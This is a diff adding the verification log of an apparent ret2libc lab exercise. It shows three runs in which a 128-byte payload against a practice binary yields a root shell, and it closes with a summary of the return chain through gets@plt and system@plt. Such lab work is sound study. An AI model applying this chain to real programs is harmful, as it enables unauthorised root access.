@@ -1,0 +1,41 @@
+[non-interactive verification: python3 verify.py, ASLR = 2]
+--- run 1 ---
+[x] Starting local process './ret2libc2'
+[+] Starting local process './ret2libc2': pid 1327
+[*] payload = 128 bytes
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+x86_64
+/mnt/e/projects/BinarySecurityLab/experiments/05_ret2libc2
+
+[verify] result = OK
+[*] Process './ret2libc2' stopped with exit code -11 (SIGSEGV) (pid 1327)
+[exit 0]
+--- run 2 ---
+[x] Starting local process './ret2libc2'
+[+] Starting local process './ret2libc2': pid 1338
+[*] payload = 128 bytes
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+x86_64
+/mnt/e/projects/BinarySecurityLab/experiments/05_ret2libc2
+
+[verify] result = OK
+[*] Process './ret2libc2' stopped with exit code -11 (SIGSEGV) (pid 1338)
+[exit 0]
+--- run 3 ---
+[x] Starting local process './ret2libc2'
+[+] Starting local process './ret2libc2': pid 1347
+[*] payload = 128 bytes
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+x86_64
+/mnt/e/projects/BinarySecurityLab/experiments/05_ret2libc2
+
+[verify] result = OK
+[*] Process './ret2libc2' stopped with exit code -11 (SIGSEGV) (pid 1347)
+[exit 0]
+
+[conclusion]
+Every run: main leave;ret -> gets@plt (write /bin/sh into buf2) -> system@plt(buf2),
+printed uid=0(root). /bin/sh did not exist in the binary beforehand.
